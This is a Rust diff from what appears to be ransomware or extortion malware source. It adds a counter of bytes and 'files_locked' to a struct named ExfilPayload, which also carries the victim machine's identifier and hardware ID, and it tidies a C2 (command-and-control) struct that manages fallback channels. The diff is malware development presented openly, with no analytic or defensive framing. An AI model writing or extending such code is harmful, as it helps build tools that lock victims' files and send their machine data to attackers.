@@ -16,11 +16,39 @@ pub trait Channel: Send + Sync {
     fn validate(&self) -> Result<(), ChannelError>;
     fn destroy(&mut self) {}
 }
+
 #[derive(Debug, Clone, PartialEq, Eq)]
+pub struct Counter {
+    pub data_size: u64,
+    pub files_locked: u64,
+}
+
+impl Counter {
+    pub fn new() -> Self {
+        Counter {
+            data_size: 0,
+            files_locked: 0,
+        }
+    }
+
+    pub fn increment(&mut self, size: u64) {
+        self.data_size += size;
+        self.files_locked += 1;
+    }
+}
+
+impl Default for Counter {
+    fn default() -> Self {
+        Self::new()
+    }
+}
+
+#[derive(Debug, Clone)]
 pub struct ExfilPayload {
     pub machine_identifier: String,
     pub machine_hardware_id: String,
-    pub nonce_hex: String,   // NEW
+    pub counter: Counter,
+    pub nonce_hex: String,
 }
 
 impl ExfilPayload {
@@ -28,6 +56,8 @@ impl ExfilPayload {
         self.machine_identifier.zeroize();
         self.machine_hardware_id.zeroize();
         self.nonce_hex.zeroize();
+        self.counter.data_size = 0;
+        self.counter.files_locked = 0;
     }
 }
 
@@ -44,7 +74,10 @@ pub struct C2 {
 
 impl C2 {
     pub fn new() -> Self {
-        C2 { channels: Vec::new(), fallback: None }
+        C2 {
+            channels: Vec::new(),
+            fallback: None,
+        }
     }
 
     pub fn with(mut self, channel: Box<dyn Channel>) -> Self {
@@ -97,5 +130,11 @@ impl C2 {
         }
         self.channels.clear();
         self.fallback = None;
+    }
+}
+
+impl Default for C2 {
+    fn default() -> Self {
+        Self::new()
     }
 }
